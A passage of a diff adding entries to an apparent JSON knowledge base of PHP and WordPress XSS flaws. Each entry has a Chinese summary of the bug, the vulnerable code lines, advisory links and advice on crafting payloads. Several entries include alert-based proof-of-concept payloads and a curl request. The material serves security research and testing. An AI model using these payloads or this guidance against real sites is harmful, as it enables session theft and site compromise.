+      "外层catch",
+      "echo getMessage",
+      "HTML错误响应"
+    ],
+    "trigger_conditions": [
+      "$samlService->handleSSORequest();",
+      "echo $e->getMessage();",
+      "$entityIdClient = $request->getIssuer()->getValue();"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-69092",
+      "https://github.com/Admidio/admidio/security/advisories/GHSA-7jxv-38f3-6xgf",
+      "https://github.com/Admidio/admidio/blob/v5.0.10/modules/sso/index.php#L108-L109",
+      "https://github.com/Admidio/admidio/blob/v5.0.10/src/SSO/Service/SAMLService.php#L399-L415"
+    ]
+  },
+  {
+    "id": "XSS-KB-0053",
+    "summary": "PHP 表单在 nonce 失败、文本为空或权限不足时保留原 POST 文本，随后用 printf(\"%s\") 原样放入 <textarea>；无法保存不是安全退出，浏览器仍会把闭合 textarea 后的标记作为 HTML 解析。适用于留言/喊话部件失败回填；payload 应先闭合 textarea，再接事件元素，并让提交进入未保存分支。",
+    "tags": [
+      "PHP",
+      "nonce失败",
+      "表单失败回填",
+      "printf",
+      "textarea",
+      "闭合标签",
+      "HTML正文"
+    ],
+    "trigger_conditions": [
+      "$shout = $unsaved_text = Football_Pool_Utils::post_string( 'shouttext' );",
+      "if ( wp_verify_nonce( $nonce, FOOTBALLPOOL_NONCE_SHOUTBOX ) !== false",
+      "printf( '<textarea id=\"shouttext-%d\" name=\"shouttext\"",
+      "$unsaved_text"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-8790",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/c5d17538-30ff-423c-bd61-d85a3f5aba74?source=cve",
+      "https://downloads.wordpress.org/plugin/football-pool.2.13.4.zip"
+    ]
+  },
+  {
+    "id": "XSS-KB-0054",
+    "summary": "PHP 全页翻译/输出缓冲在 WordPress 已做输入转义之后，把内部占位标记 #!trpst# 与 #!trpen# 全局替换成尖括号，令原本无害的搜索词变成真实 HTML 标签。适用于后置模板翻译、标记还原或 HTML 重写；payload 应用标记代替 < 与 >，保持中间过滤阶段无原始尖括号，再让后置替换生成事件标签。",
+    "tags": [
+      "PHP",
+      "后置str_ireplace",
+      "占位标记还原",
+      "转义后解码",
+      "全页输出缓冲",
+      "#!trpst#",
+      "#!trpen#"
+    ],
+    "trigger_conditions": [
+      "$output = str_ireplace('#!trpst#', '<', $output);",
+      "$output = str_ireplace('#!trpen#', '>', $output);"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-17505",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/81d28e90-252f-4b5f-a55b-8cb96292538e?source=cve",
+      "https://downloads.wordpress.org/plugin/translatepress-multilingual.3.2.5.zip"
+    ]
+  },
+  {
+    "id": "XSS-KB-0055",
+    "summary": "PHP 从 Base64 JSON 读取签名参数，却用宽松 != 把 HMAC 字符串与 JSON 布尔 nonce 比较；布尔 true 可与非空字符串宽松相等，绕过验证后 selfTest 被直接拼进 HTML 响应。适用于带签名的预热、缓存自检或诊断接口；payload 应保持 JSON 类型为布尔 true，并把 HTML 放入后续回显字段，而非尝试猜 HMAC。",
+    "tags": [
+      "PHP",
+      "base64_decode",
+      "json_decode",
+      "HMAC",
+      "宽松!=",
+      "布尔true",
+      "自检字段",
+      "HTML正文"
+    ],
+    "trigger_conditions": [
+      "$prms = @json_decode( @base64_decode( Gen::SanitizeTextData( $prms ) ), true );",
+      "return( Net::UrlAddArgs( $url, array( 'seraph_accel_prep' => @base64_encode( @json_encode( array_merge( $prepArgs, array( 'nonce' => hash_hmac( 'md5', '' . $tmStamp, GetSalt() ), '_tm' => '' . $tmStamp ) ) ) ) ) ) );",
+      "$content = 'selfTest-' . $seraph_accel_g_prepPrms[ 'selfTest' ];"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-17532",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/5aeea62b-bd6c-4fe2-8c0f-8c9919688e87?source=cve",
+      "https://downloads.wordpress.org/plugin/seraphinite-accelerator.2.29.18.zip"
+    ]
+  },
+  {
+    "id": "XSS-KB-0056",
+    "summary": "PHP 搜索路由先 strip_tags()、再做 HTML 特殊字符编码，最后才 urldecode()；单次百分号编码的标签在前两步仍是普通文本，末尾解码使其恢复为可执行 HTML。适用于清洁 URL、路由参数或目录名回显；payload 应把尖括号等关键字符 URL 编码一次，并核对该值最终进入 HTML 正文。",
+    "tags": [
+      "PHP",
+      "strip_tags",
+      "serendipity_specialchars",
+      "后置urldecode",
+      "编码顺序错误",
+      "URL编码标签",
+      "HTML正文"
+    ],
+    "trigger_conditions": [
+      "$serendipity['GET']['searchTerm'] = urldecode(serendipity_specialchars(strip_tags(implode(' ', $search))));"
+    ],
+    "example_code": "https://example.com/search/zz%3Csvg/onload%3Dalert%601%60%3Ezz",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-73628",
+      "https://github.com/s9y/Serendipity/security/advisories/GHSA-6c2x-mjmq-vx4q",
+      "https://github.com/s9y/Serendipity/blob/2.6.0/include/functions_routing.inc.php#L198"
+    ]
+  },
+  {
+    "id": "XSS-KB-0057",
+    "summary": "PHP 短代码入口对 header_format 做 wp_kses()，但同一输出函数还由无需登录的 AJAX action 调用；AJAX 路径直接让请求字段进入 output_grouped()，其中 str_replace() 后 echo 原始头格式。适用于多个入口复用同一渲染函数但净化只在某入口执行；payload 应从未净化的 AJAX 路径传入 HTML 标记，并满足有分组结果的输出分支。",
+    "tags": [
+      "PHP",
+      "wp_kses",
+      "短代码与AJAX路径不一致",
+      "未授权AJAX",
+      "str_replace",
+      "HTML正文",
+      "header_format"
+    ],
+    "trigger_conditions": [
+      "$args[$arg] = wp_kses($args[$arg], $allowedposttags); //shorcode doesn't accept html",
+      "if( $_REQUEST['action'] == 'search_events_grouped' && defined('DOING_AJAX') ) {",
+      "add_action('wp_ajax_nopriv_search_events_grouped','em_ajax_search_and_pagination');",
+      "echo str_replace('#s', $EM_DateTime->i18n($format), $args['header_format']);"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-17089",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/a56d1a9e-7564-41b0-af03-c272ffbbbb97?source=cve",
+      "https://downloads.wordpress.org/plugin/events-manager.7.4.0.1.zip"
+    ]
+  },
+  {
+    "id": "XSS-KB-0058",
+    "summary": "PHP 对已由请求层解码的 GET 值再次 urldecode()，在数据库未命中分支又调用 stripslashes()，最后把值原样回填 HTML value；双重解码与反斜杠去除可把过滤前不显眼的编码引号还原为属性分隔符。适用于后台编辑表单按键查找失败后的回填；payload 应测试双重编码的引号，并确保键未命中以进入该分支。",
+    "tags": [
+      "PHP",
+      "重复urldecode",
+      "stripslashes",
+      "未命中回退分支",
+      "HTML属性",
+      "input value",
+      "双重编码"
+    ],
+    "trigger_conditions": [
+      "$currentplace = urldecode($_GET['place']);",
+      "$savedplaceid = stripslashes($currentplace);",
+      "<input id=\"gplaceid\" style=\"width: 300px;\" value=\"<?php echo stripslashes($savedplaceid); ?>\" class=\"w3-input w3-border w3-round\" type=\"text\" placeholder=\"e.g.: ChIJOUW7JL0RYogRgDxol-LP_sU\">"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-13015",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/815054e2-c575-439a-9a66-fce251b4da80?source=cve",
+      "https://downloads.wordpress.org/plugin/wp-google-places-review-slider.18.1.zip"
+    ]
+  },
+  {
+    "id": "XSS-KB-0059",
+    "summary": "PHP 用松散数值比较 `$_GET[\"id\"]>0` 作唯一入口检查，却原样把同一字符串写入双引号 HTML 属性；带数字前缀的非纯数字输入仍可通过比较，addslashes() 也不改变浏览器的属性定界规则。适用于参数表面上应为整数的管理页；payload 应保留正数前缀，再接匹配引号与事件属性或新标签。",
+    "tags": [
+      "PHP",
+      "宽松数值比较",
+      "数字前缀",
+      "addslashes",
+      "HTML属性",
+      "原始GET回填"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-18344",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/c7370cbc-f681-49d7-9330-762443202529?source=cve"
+    ]
+  },
+  {
+    "id": "XSS-KB-0060",
+    "summary": "PHP 重定向检查仅验证目标是以 / 开头的相对路径，却随后把原始目标回显到双引号 href；URL 安全性不等于 HTML 属性安全。适用于取消、返回、下一步链接；payload 以可通过相对路径检查的 / 开头，随后放入双引号和事件属性。",
+    "tags": [
+      "PHP",
+      "相对URL校验",
+      "href属性",
+      "引号逃逸",
+      "事件属性"
+    ],
+    "trigger_conditions": [
+      "if (strpos($url, '/') === 0 && strpos($url, '//') !== 0) {",
+      "<a href=\"<?php echo $_REQUEST['cancelUri']; ?>\" class=\"btn btn-link btn-block\">"
+    ],
+    "example_code": "curl -s \"http://target/userLogin.php?cancelUri=/%22%20onmouseover=%22alert(1)//\"",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-85159",
+      "https://github.com/WWBN/AVideo/security/advisories/GHSA-mw3g-2292-vw4c"
+    ]
+  },
+  {
+    "id": "XSS-KB-0061",
+    "summary": "PHP 把 Referer/Origin 原文写入内联 JavaScript 注释；攻击者控制的路径中出现 */ 可提前结束块注释，使后续内容按脚本执行。适用于诊断注释、调试页脚及来源日志内联脚本；payload 以注释终止符、语句和重新打开注释组合，并核对浏览器是否发送完整 Referer。",
+    "tags": [
+      "PHP",
+      "HTTP_REFERER",
+      "HTTP_ORIGIN",
+      "内联JavaScript",
+      "块注释逃逸",
+      "注释终止符"
+    ],
+    "trigger_conditions": [
+      "echo PHP_EOL, \"/** showAlertMessage !requestComesFromSafePlace [\" . getRefferOrOrigin() . \"] **/\";"
+    ],
+    "example_code": "GET /\nReferer: http://evil.example/*/alert(document.domain);/*",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-89239",
+      "https://github.com/WWBN/AVideo/security/advisories/GHSA-3pp9-g99w-qw3j"
+    ]
+  },
+  {
+    "id": "XSS-KB-0062",
+    "summary": "PHP 的 json_encode()/wp_json_encode() 只保证 JSON 字符串自身语法，不保证外层单引号 JavaScript 字符串安全；若把其结果再次包在单引号中，输入的单引号仍可结束外层字符串。适用于过滤器状态、时间线配置和导出确认脚本；payload 用单引号结束外层字面量，再拼接可执行语句，并注意页面分支与登录条件。",
+    "tags": [
+      "PHP",
+      "json_encode",
+      "wp_json_encode",
+      "二次字符串包裹",
+      "单引号JS上下文",
+      "内联脚本"
+    ],
+    "trigger_conditions": [
+      "var woof_current_values = '[]';",
+      "'options'              : '<?php echo wp_json_encode( $this->options ); ?>',",
+      "var idListStr = '<?= json_encode($idList) ?>'"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-18562",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/dca6bd12-5adf-48fa-b24f-198f13250080?source=cve",
+      "https://plugins.trac.wordpress.org/browser/woocommerce-products-filter/tags/1.4.1/index.php#L1116",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-92561",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/e8645b58-6b2a-4659-a002-d622453bea42?source=cve",
+      "https://plugins.trac.wordpress.org/browser/booking/tags/11.8.2/core/timeline/v2/wpbc-class-timeline_v2.php#L593",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-95665",
+      "https://github.com/MISP/MISP/commit/ad4ff238d",
+      "https://github.com/MISP/MISP/commit/ad4ff238d.patch"
+    ]
+  },
+  {
+    "id": "XSS-KB-0063",
+    "summary": "PHP 调试或测试入口把 print_r() 的请求数组直接包进 <pre>；pre 只改变排版，不让 HTML 变成纯文本。适用于公开调试开关、遗留测试脚本；payload 应放在最终被打印的参数值中，以 HTML 标签或事件标签验证浏览器解析，并满足各入口的配置/路由门槛。",
+    "tags": [
+      "PHP",
+      "print_r",
+      "调试输出",
+      "pre元素",
+      "HTML正文",
+      "原始请求数组"
+    ],
+    "trigger_conditions": [
+      "if ( isset( $_REQUEST['relevanssi_debug'] ) && 'on' === get_option( 'relevanssi_debugging_mode' ) ) { // phpcs:ignore WordPress.Security.NonceVerification",
+      "print_r( $array_value ); // phpcs:ignore WordPress.PHP.DevelopmentFunctions.error_log_print_r",
+      "echo \"<pre>POST data: \" . print_r($_POST, true) . \"</pre>\";"
+    ],
+    "example_code": "<img src=x onerror=alert(1)>",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-19985",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/d07fe28c-f76e-42b2-b894-be316004235a?source=cve",
+      "https://plugins.trac.wordpress.org/browser/relevanssi/tags/4.28.1/lib/debug.php#L27",
+      "https://plugins.trac.wordpress.org/browser/relevanssi/tags/4.28.1/lib/debug.php#L65-L70",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-63190",
+      "https://github.com/fearlessgeekmedia/FearlessCMS/security/advisories/GHSA-3mq8-hrhf-7hv6",
+      "https://github.com/fearlessgeekmedia/FearlessCMS/blob/0.1.3/admin/debug_save_flow.php"
+    ]
+  },
+  {
+    "id": "XSS-KB-0064",
+    "summary": "PHP 查询调试格式化器把查询条件重新序列化并作为原始 HTML 输出，绕过模板解析器/HTML Sanitizer；SQL 字面量的数据库转义也不等于 HTML 编码。适用于公开 query debug、format=debug 等诊断视图；payload 应放在可原样进入调试串的文本型条件值，并打开相应调试分支。",
+    "tags": [
+      "PHP",
+      "查询调试",
+      "原始HTML",
+      "OutputPage::addHTML",
+      "SQL转义非HTML转义",
+      "文本型条件"
+    ],
+    "trigger_conditions": [],
+    "example_code": "Special:Ask?q=[[Text::<script>alert(document.domain)</script>]]&debug=1",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-77610",
+      "https://github.com/SemanticMediaWiki/SemanticMediaWiki/security/advisories/GHSA-q5fm-9mx6-44f4"
+    ]
+  },
+  {
+    "id": "XSS-KB-0065",
+    "summary": "PHP 将未签名的 base64url JSON 游标解码后，在排序锚点不匹配的错误分支把游标字段拼入原始错误字符串，最终以 HTML 错误框输出；错误消息键的净化并不覆盖任意原始字符串。适用于分页游标、状态 token、查询错误展示；payload 应伪造可解码游标，把标记放在 sort_prop/sort_order，并故意触发排序不匹配。",
+    "tags": [
+      "PHP",
+      "未签名游标",
+      "base64url JSON",
+      "错误分支",
+      "Html::errorBox",
+      "原始HTML"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-77616",
+      "https://github.com/SemanticMediaWiki/SemanticMediaWiki/security/advisories/GHSA-cx86-7xwp-w9wf"
+    ]
+  },
+  {
+    "id": "XSS-KB-0066",
+    "summary": "PHP 先对请求中的 Base64 文本调用 sanitize_text_field()，后调用 base64_decode() 并原样拼入 HTML 消息；净化器只看见编码后的字母，解码后危险标签才出现。适用于回跳 URI、主机名、状态字段等编码参数；payload 将 HTML 标签编码成 Base64，满足消息分支条件后在解码输出点触发。",
+    "tags": [
+      "PHP",
+      "sanitize_text_field",
+      "base64_decode",
+      "先净化后解码",
+      "HTML消息"
+    ],
+    "trigger_conditions": [
+      "'Token does not match the content of ' . base64_decode(sanitize_text_field($_REQUEST['uri'])) . (isset($_REQUEST['host']) ? '. Either ' . base64_decode(sanitize_text_field($_REQUEST['host'])) . ' is not pointed",
+      "echo $messageArr['msg'];"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-17577",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/20816039-0b1c-420a-b5f4-b5370d0331da?source=cve",
+      "https://plugins.trac.wordpress.org/browser/ssl-zen/tags/4.7.42/ssl_zen/classes/class.ssl_zen_messages.php#L44",
+      "https://plugins.trac.wordpress.org/browser/ssl-zen/tags/4.7.42/ssl_zen/classes/class.ssl_zen_admin.php#L863"
+    ]
+  },
+  {
+    "id": "XSS-KB-0067",
+    "summary": "PHP 用宽松的来源地址正则判断是否为搜索引擎 Referer：模式允许普通路径片段匹配，再用 parse_str() 解码其 q/p 参数并无转义替换到广告模板。适用于动态标签、广告位和来源词回显；payload 在可控 Referer 路径中放入伪搜索域片段，在查询词放入 HTML 片段，并要求页面实际启用该动态标签。",
+    "tags": [
+      "PHP",
+      "Referer白名单正则",
+      "路径伪域名",
+      "parse_str",
+      "动态标签替换",
+      "HTML正文"
+    ],
+    "trigger_conditions": [
+      "if (preg_match (\"/[\\.\\/](google|yahoo|bing|ask)\\.[a-z\\.]{2,5}[\\/]/i\", $referrer, $search_engine)){",
+      "parse_str ($referrer_query, $value);",
+      "$ad_data = preg_replace (\"/{search-query}/i\",       $ai_wp_data [AI_TAGS]['SEARCH_QUERY'],      $ad_data);"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-19902",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/5d632cce-40a9-4969-b213-8370ae75287e?source=cve",
+      "https://plugins.trac.wordpress.org/browser/ad-inserter/tags/2.8.18/ad-inserter.php#L13018-L13028",
+      "https://plugins.trac.wordpress.org/browser/ad-inserter/tags/2.8.18/ad-inserter.php#L13093"
+    ]
+  },
+  {
+    "id": "XSS-KB-0068",
+    "summary": "PHP 从 REQUEST_URI 解析查询串，经 parse_str() 解码后用不重新编码值的 build_query() 拼回 URL，最后把 URL 原样写入 data-* 属性；原始百分号编码的引号在中间转成属性分隔符。适用于分页、加载更多和 AJAX 下一页链接；payload 在查询值放 URL 编码的引号与事件属性，满足组件启用条件。",
+    "tags": [
+      "PHP",
+      "REQUEST_URI",
+      "parse_str",
+      "build_query不编码",
+      "URL重组",
+      "data属性",
+      "属性逃逸"
+    ],
+    "trigger_conditions": [
+      "$requestedUri .= $_SERVER['REQUEST_URI'];",
+      "parse_str( $pieces['query'], $query );",
+      "$widget_content = preg_replace('%data-next-page\\=\"[^\"]+\"%', 'data-next-page=\"' . $data_next_page . '\"', $widget_content);"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-87869",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/7f0f453c-ca01-4ccc-b8c0-4468db40386a?source=cve",
+      "https://plugins.trac.wordpress.org/browser/filter-everything/tags/1.9.6/src/UrlManager.php#L197-L215",
+      "https://plugins.trac.wordpress.org/browser/filter-everything/tags/1.9.6/src/wpc-third-party.php#L793"
+    ]
+  },
+  {
+    "id": "XSS-KB-0069",
+    "summary": "PHP 侧参数过滤未把特定 URL 字段归入 URL 净化分支，HTML 编码过滤后又 urldecode()，使双重 URL 编码的 HTML 元字符在过滤之后恢复并进入带引号属性。适用于通用请求过滤器存在字段特例和后置解码的页面；payload 选中遗漏字段，对属性分隔符做双重 URL 编码，再按目标属性构造事件属性。",
+    "tags": [
+      "PHP",
+      "字段分类遗漏",
+      "HTML编码后解码",
+      "urldecode后置",
+      "双重URL编码",
+      "HTML属性"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-63156",
+      "https://www.vulncheck.com/advisories/omnispace-agora-project-reflected-xss-via-visiourl-parameter",
+      "https://www.akailabs.fr/blog/multiple-vulnerabilities-in-agora-project-26-5-2#cve-2026-63156-reflected-xss-via-visiourl-parameter"
+    ]
+  },
+  {
+    "id": "XSS-KB-0070",
+    "summary": "PHP 通过 parse_str() 展开请求参数后，把调用方可控的表单配置塞进通用表单组件的 raw other 属性选项；通用组件把它按属性串而非普通文本处理。适用于动态表单生成器和可扩展选项数组；payload 应经请求参数控制属性串边界，再插入事件属性或新元素，并满足生成对应字段的页面配置。",
+    "tags": [
+      "PHP",
+      "parse_str",
+      "动态表单",
+      "raw other选项",
+      "HTML属性",
+      "属性注入"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-114407",
+      "https://github.com/e107inc/e107/security/advisories/GHSA-g7rc-4jvq-27m9"
+    ]
+  },
+  {
+    "id": "XSS-KB-0071",
+    "summary": "PHP 遍历查询字符串的参数名并把参数名写入 HTML option 的 value 属性；只净化参数值或仅允许固定参数键，都不能保护作为属性内容的键。适用于筛选器、小组件和查询条件回填；payload 放在查询参数名中，以引号结束 value 并追加事件属性。",
+    "tags": [
+      "PHP",
+      "查询参数名",
+      "动态键",
+      "option value属性",
+      "属性逃逸"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-92554",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/0a60b55b-0c76-4b7c-9d16-a3cbd181eb3b?source=cve"
+    ]
+  },
+  {
+    "id": "XSS-KB-0072",
+    "summary": "PHP Ajax 处理器虽以 sanitize_text_field() 处理请求字段，且末尾对结果变量调用 wp_kses()，但内部渲染函数先以 echo 把 sprintf() 拼出的未编码属性直接发往响应；净化一个尚未接收这些字节的缓冲区无效。适用于生成 select/表单片段的公开 Ajax 入口；payload 应在 sanitize_text_field() 不移除的引号处退出 data-* 属性，补入可触发的事件属性，并满足公开 nonce 与分支条件。",
+    "tags": [
+      "PHP",
+      "sanitize_text_field",
+      "wp_kses错位",
+      "先echo后净化",
+      "Ajax HTML片段",
+      "data属性",
+      "匿名nonce"
+    ],
+    "trigger_conditions": [
+      "$field_attr = isset( $_POST['field_attr'] ) ? array_map( 'sanitize_text_field', wp_unslash( $_POST['field_attr'] ) ) : [];",
+      "if ( ! wp_verify_nonce( $nonce, 'wpuf_nonce' ) ) {",
+      "die( wp_kses( $result, $allowed_tags ) );",
+      "'data-required=\"%s\" data-type=\"select\" data-form-id=\"%d\"',",
+      "$attr['required'],",
+      "echo str_replace( '<select', '<select ' . $dataset, $select ); // phpcs:ignore WordPress.XSS.EscapeOutput.OutputNotEscaped"
+    ],
+    "example_code": "\" onfocus=\"alert(document.domain)\" autofocus=\"",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-115277",
+      "https://wpscan.com/vulnerability/b3f0ca09-1c63-4a34-90bf-7b220fcec556/",
+      "https://plugins.trac.wordpress.org/browser/wp-user-frontend/tags/4.3.13/wpuf-functions.php#L2077-L2156",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-103962",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/7e9e7f3e-900c-4e84-8226-8dc6450b0a31?source=cve"
+    ]
+  },
+  {
+    "id": "XSS-KB-0073",
+    "summary": "PHP 的 xajax/XML 命令序列化器把可控字段拼入双引号 XML 属性而不做 XML 属性编码；页面的预先会话检查只覆盖 POST xajax，GET xajax 请求可在登录检查前进入响应构造。适用于后台更新记录、旧式 XML-Ajax 框架；payload 以 XML 属性引号逃逸并插入浏览器可执行的 XHTML 节点，同时选择遗漏的 GET 分支。",
+    "tags": [
+      "PHP",
+      "xajax",
+      "GET与POST鉴权不一致",
+      "XML属性",
+      "XHTML注入",
+      "双引号逃逸"
+    ],
+    "trigger_conditions": [
+      "if (!empty($_POST['xajax'])) {",
+      "foreach($aAttributes as $sAttribute => $sValue)",
+      "$xml .= \" $sAttribute=\\\"$sValue\\\"\";"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-108560",
+      "https://hackerone.com/reports/4075098",
+      "https://www.revive-adserver.com/security/revive-sa-2026-004/",
+      "https://github.com/revive-adserver/revive-adserver/commit/770130171",
+      "https://github.com/revive-adserver/revive-adserver/commit/8c449079d"
+    ]
+  },
+  {
+    "id": "XSS-KB-0074",
+    "summary": "PHP 控制器把未验证的查询字段拼进组件标识，模板又把该标识同时嵌入同一脚本的函数实参与赋值右侧两个双引号 JavaScript 字符串；简单分号逃逸会使其中一个位置语法错误。适用于复用同一变量的内联脚本；payload 应选择在两个位置都合法的表达式连接形式，并满足登录及各视图权限门槛。",
+    "tags": [
+      "PHP",
+      "fromQuery",
+      "内联JavaScript",
+      "双sink语法约束",
+      "JS表达式连接",
+      "双引号字符串"
+    ],
+    "trigger_conditions": [
+      "$module_id = $this->params()->fromQuery('module_id');",
+      "'component_id'          => \"0-\" . $module_id,",
+      "selectThis(\"<?php echo $this->component_id; ?>\");",
+      "selected_component = \"<?php echo $this->component_id; ?>\";"
+    ],
+    "example_code": "x%22%2Calert%28document.cookie%29%7C%7C%22",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-126474",
+      "https://github.com/openemr/openemr/security/advisories/GHSA-mccm-83g2-7v57",
+      "https://github.com/openemr/openemr/blob/v8_2_0/interface/modules/zend_modules/module/Acl/src/Acl/Controller/AclController.php",
+      "https://github.com/openemr/openemr/blob/v8_2_0/interface/modules/zend_modules/module/Acl/view/acl/acl/index.phtml"
+    ]
+  },
+  {
+    "id": "XSS-KB-0075",
+    "summary": "PHP 侧自动建议接口把 POST 标识原样传入模板的 id/事件属性，并以 terminal HTML 片段返回；前端把响应插入 DOM 后，破出的新元素事件可立即触发，而不必等待原元素点击。适用于搜索建议、动态行或 Ajax 表单片段；payload 用双引号结束属性后插入自触发元素，并确保数据匹配使结果行分支实际渲染。",
+    "tags": [
+      "PHP",
+      "POST标识",
+      "HTML属性",
+      "终端HTML片段",
+      "DOM插入",
+      "自触发事件"
+    ],
+    "trigger_conditions": [
+      "$searchEleNo  = $request->getPost()->searchEleNo;",
+      "$index->setTerminal(true);",
+      "id=\"<?php echo $fill . '_' . $this->searchEleNo . '_' . $lineNo; ?>\"",
+      "onClick='fill(\"<?php echo $this->escapeHtml($value['fname']) . ' ' . $this->escapeHtml($value['lname']) . '|' . $this->escapeHtml($value['pid']); ?>\", \"<?php echo $this->searchType; ?>\", \"<?php echo $this->searchEleNo;?>\" , \"<?php echo $this->searchMode; ?>\");'>"
+    ],
+    "example_code": "x%22%3E%3Cimg%20src%3Dx%20onerror%3Dalert%28document.cookie%29%3E",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-126475",
+      "https://github.com/openemr/openemr/security/advisories/GHSA-pv5m-vjm7-x355",
+      "https://github.com/openemr/openemr/blob/v8_2_0/interface/modules/zend_modules/module/Application/src/Application/Controller/IndexController.php",
+      "https://github.com/openemr/openemr/blob/v8_2_0/interface/modules/zend_modules/module/Application/view/application/index/auto-suggest.phtml"
+    ]
+  },
+  {
+    "id": "XSS-KB-0076",
+    "summary": "PHP 错误处理器从服务器变量 SCRIPT_NAME 派生基础路径，错误模板却把派生 URL 原样写入 base href、站点 logo 链接和表单 action；某些 Web 服务器/SAPI 配置会让 SCRIPT_NAME 含请求路径，从而使异常页反射路径元字符。适用于 404/503/未捕获异常的降级模板；payload 应放在可进入 SCRIPT_NAME 的路径并触发错误页，先核对部署配置，再测试属性逃逸。",
+    "tags": [
+      "PHP",
+      "SCRIPT_NAME",
+      "错误页",
+      "派生URL",
+      "base href",
+      "HTML属性",
+      "服务器配置前提"
+    ],
+    "trigger_conditions": [
+      "<base href=\"<?php echo $this->getSkinUrl()?>\" />",
+      "<a href=\"<?php echo $this->getBaseUrl()?>\" title=\"OpenMage\" class=\"logo\"><img src=\"images/logo.svg\" alt=\"OpenMage\" height=\"35\" /></a>",
+      "<form action=\"<?php echo \"{$this->getBaseUrl(true)}errors/report.php?id={$this->reportId}\" ?>\" method=\"post\" id=\"form-validate\">"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-128053",
+      "https://github.com/OpenMage/magento-lts/security/advisories/GHSA-6pvw-8mv9-r8vr",
+      "https://github.com/OpenMage/magento-lts/commit/0bcec215c25941f900d46657d63fd0862960edf6"
+    ]
+  },
+  {
+    "id": "XSS-KB-0077",
+    "summary": "PHP 的 CSV/DSV 导出器原样把请求控制的分隔符拼进导出正文；特殊页面分支直接 echo 导出结果，绕开正常文件下载的 Content-Type/Content-Disposition，浏览器遂把内容当 HTML 解析。适用于可在文件下载与页面内响应之间切换的导出接口；payload 放入 separator/valuesep 等分隔符并选择直接响应分支，不能只测试正常附件下载路径。",
+    "tags": [
+      "PHP",
+      "CSV/DSV分隔符",
+      "导出正文",
+      "text/html MIME",
+      "绕开附件下载",
+      "Special:Ask"
+    ],
+    "trigger_conditions": [
+      "$vsep = str_replace( '_', ' ', $this->params['valuesep'] );",
+      "$row_items[] = implode( $vsep, $growing );",
+      "return implode( $this->params['separator'], array_map( [ $this, 'encodeDSV' ], $fields ) );",
+      "} elseif ( $request_type === 'special_page' ) {",
+      "echo $printer->getResult( $res, $this->params, SMW_OUTPUT_FILE ) . RemoteRequest::REQUEST_ID;"
+    ],
+    "example_code": "\"><script>alert(document.domain)</script>",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-130788",
+      "https://github.com/SemanticMediaWiki/SemanticMediaWiki/security/advisories/GHSA-54fg-5p78-mhg8",
+      "https://github.com/SemanticMediaWiki/SemanticMediaWiki/blob/4d4d8c3/src/Query/ResultPrinters/CsvFileExportPrinter.php",
+      "https://github.com/SemanticMediaWiki/SemanticMediaWiki/blob/4d4d8c3/src/Query/ResultPrinters/DsvResultPrinter.php",
+      "https://github.com/SemanticMediaWiki/SemanticMediaWiki/blob/4d4d8c3/src/MediaWiki/Specials/SpecialAsk.php"
+    ]
+  },
+  {
+    "id": "XSS-KB-0078",
